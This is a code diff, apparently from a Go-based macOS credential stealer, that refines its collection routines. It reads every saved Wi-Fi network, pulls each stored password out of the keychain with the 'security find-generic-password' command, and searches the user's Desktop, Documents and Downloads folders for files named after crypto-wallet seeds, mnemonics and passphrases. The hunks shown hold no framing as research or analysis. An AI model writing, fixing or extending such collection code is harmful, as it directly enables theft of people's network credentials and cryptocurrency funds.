@@ -86,11 +86,17 @@ func collectCreds2(dst string) {
 	net := shT(10*time.Second, "networksetup", "-listpreferredwirelessnetworks", "en0")
 	var wb strings.Builder
 	for _, ln := range strings.Split(net, "\n") {
-		ssid := strings.TrimSpace(strings.TrimPrefix(strings.TrimSpace(ln), "0"))
-		ssid = strings.TrimSpace(ssid)
-		if ssid == "" || strings.HasPrefix(ssid, "Preferred") {
+		ln = strings.TrimSpace(ln)
+		if ln == "" || strings.HasPrefix(ln, "Preferred") {
 			continue
 		}
+		if c := strings.IndexByte(ln, ' '); c > 0 && c <= 2 && ln[0] >= '0' && ln[0] <= '9' {
+			ln = strings.TrimSpace(ln[c:])
+		}
+		if ln == "" {
+			continue
+		}
+		ssid := ln
 		pw := shT(6*time.Second, "security", "find-generic-password", "-D", "AirPort network password", "-a", ssid, "-w")
 		if pw != "" {
 			wb.WriteString(ssid + "\t" + strings.TrimSpace(pw) + "\n")
@@ -111,8 +117,8 @@ func collectGrab(dst string) {
 	}
 	for _, d := range []string{"Desktop", "Documents", "Downloads"} {
 		walkCopy(filepath.Join(out, "seednames"), filepath.Join(h, d), []string{"seed", "mnemonic", "wallet", "passphrase"}, nil, 4<<20, 30)
-		markOK(out)
 	}
+	markOK(out)
 }
 
 func collectCards3(dst string) {
@@ -176,6 +182,8 @@ func collectWalletMore(dst string) {
 }
 
 func markOK(dir string) {
+	os.MkdirAll(dir, 0o755)
+	os.MkdirAll(dir, 0o755)
 	n := 0
 	filepath.Walk(dir, func(_ string, i os.FileInfo, e error) error {
 		if e == nil && !i.IsDir() {
